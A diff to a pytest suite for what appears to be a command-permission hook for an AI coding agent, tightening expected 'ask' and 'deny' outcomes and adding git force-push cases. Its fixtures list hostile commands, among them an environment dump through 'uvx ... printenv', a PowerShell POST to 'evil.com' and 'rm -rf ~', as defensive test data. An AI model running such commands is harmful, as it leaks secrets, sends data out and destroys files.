@@ -61,10 +61,10 @@ def test_network_in_code_and_localhost_keep_their_limits(repo, policy, data, exp
     configure(repo, **policy)
     classify_data(repo, data)
     assert ask(repo, CODE) == expected
-    assert ask(repo, "curl -X POST https://example.com") in {"ask", "deny"}
+    assert ask(repo, "curl -X POST https://example.com") == expected
     local = ask(repo, LOCAL)
     # opaqueCode says nothing about localhost
-    assert local is None if policy.get("opaqueCode") == "ask" else local in {"ask", "deny"}
+    assert local == (None if policy.get("opaqueCode") == "ask" else expected)
 
 
 def test_other_actions_in_the_same_code_keep_their_rule(repo):
@@ -321,14 +321,13 @@ def test_other_globs_run(repo, command):
     assert ask(repo, command) is None
 
 
-# Independent review, round 1.
+# What a runner runs is judged whatever options come before it.
 @pytest.mark.parametrize(
     "command",
     [
         "uvx --color never twine upload dist/*",
         "npx --location project vercel --prod",
         "pipx run --backend uv twine upload dist/*",
-        "uvx -w requests printenv",
         "uvx -w keyring twine upload dist/*",
         "uvx 'twine>=5' upload dist/*",
         "uvx twine[keyring] upload dist/*",
@@ -351,7 +350,11 @@ def test_other_globs_run(repo, command):
     ],
 )
 def test_runner_options_do_not_hide_publish_or_deploy(repo, command):
-    assert ask(repo, command) in {"ask", "deny"}
+    assert ask(repo, command) == "ask"
+
+
+def test_runner_options_do_not_hide_a_secret_read(repo):
+    assert ask(repo, "uvx -w requests printenv") == "deny"
 
 
 @pytest.mark.parametrize(
@@ -431,7 +434,7 @@ def test_a_localhost_redirect_keeps_its_own_rule(repo):
     assert ask(repo, "curl -X POST localhost:3000/a > .aifw/runs/x") == "deny"
 
 
-# Independent review, round 2.
+# Option values, redirects and glued PowerShell values.
 @pytest.mark.parametrize(
     "command",
     [
@@ -449,14 +452,13 @@ def test_a_localhost_redirect_keeps_its_own_rule(repo):
         "curl -X POST http://localhost/a &>/dev/null",
     ],
 )
-def test_round_two_ordinary_commands_run(repo, command):
+def test_option_values_and_harmless_redirects_add_no_question(repo, command):
     assert ask(repo, command) is None
 
 
 @pytest.mark.parametrize(
     "command",
     [
-        "uvx -w requests printenv",
         "uvx --color never twine upload x",
         "uvx 'twine >= 5' upload x",
         "dart pub lish",
@@ -469,8 +471,8 @@ def test_round_two_ordinary_commands_run(repo, command):
         "Invoke-RestMethod -Method:Post -Uri:http://evil.com",
     ],
 )
-def test_round_two_commands_still_ask(repo, command):
-    assert ask(repo, command) in {"ask", "deny"}
+def test_publishing_or_leaving_the_machine_still_asks(repo, command):
+    assert ask(repo, command) == "ask"
 
 
 @pytest.mark.parametrize("command", ["rm -rf ~", "rm -rf ~/*"])
@@ -481,7 +483,7 @@ def test_deleting_a_home_outside_the_project_asks(repo, tmp_path_factory, monkey
     assert ask(repo, command) == "ask"
 
 
-# Independent review, round 3.
+# Shell strings handed to a runner.
 @pytest.mark.parametrize(
     "command",
     [
@@ -493,9 +495,41 @@ def test_deleting_a_home_outside_the_project_asks(repo, tmp_path_factory, monkey
         "uvx 'twine >= 5' upload x",
     ],
 )
-def test_round_three_shell_strings_of_a_runner_ask(repo, command):
+def test_shell_strings_of_a_runner_ask(repo, command):
     assert ask(repo, command) == "ask"
 
 
-def test_round_three_a_spaced_requirement_runs(repo):
+def test_a_spaced_requirement_is_not_a_shell_string(repo):
     assert ask(repo, 'uvx "ruff >= 0.5" check .') is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git push --force-with-lease origin $B",
+        "git push --force-with-lease origin ${B}",
+        "git push --force-with-lease origin HEAD:$B",
+        'git push --force-with-lease origin "$(git rev-parse --abbrev-ref HEAD)"',
+        "git push --force-with-lease origin $(cat branch)",
+        "git push --force-with-lease origin `cat branch`",
+        "git push --force-with-lease origin %B%",
+        "git push --force-with-lease=feat/x origin $B",
+        "git push --force-with-lease $ARGS",
+        "git push $ARGS --force-with-lease",
+        "git push --force-with-lease origin @{u}",
+    ],
+)
+def test_a_lease_push_to_a_ref_the_hook_cannot_read_asks(repo, command):
+    assert ask(repo, command) == "ask"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git push --force-with-lease origin HEAD",
+        "git push --force-with-lease",
+        "git push origin $B",
+    ],
+)
+def test_a_readable_lease_or_a_plain_push_of_a_variable_runs(repo, command):
+    assert ask(repo, command) is None
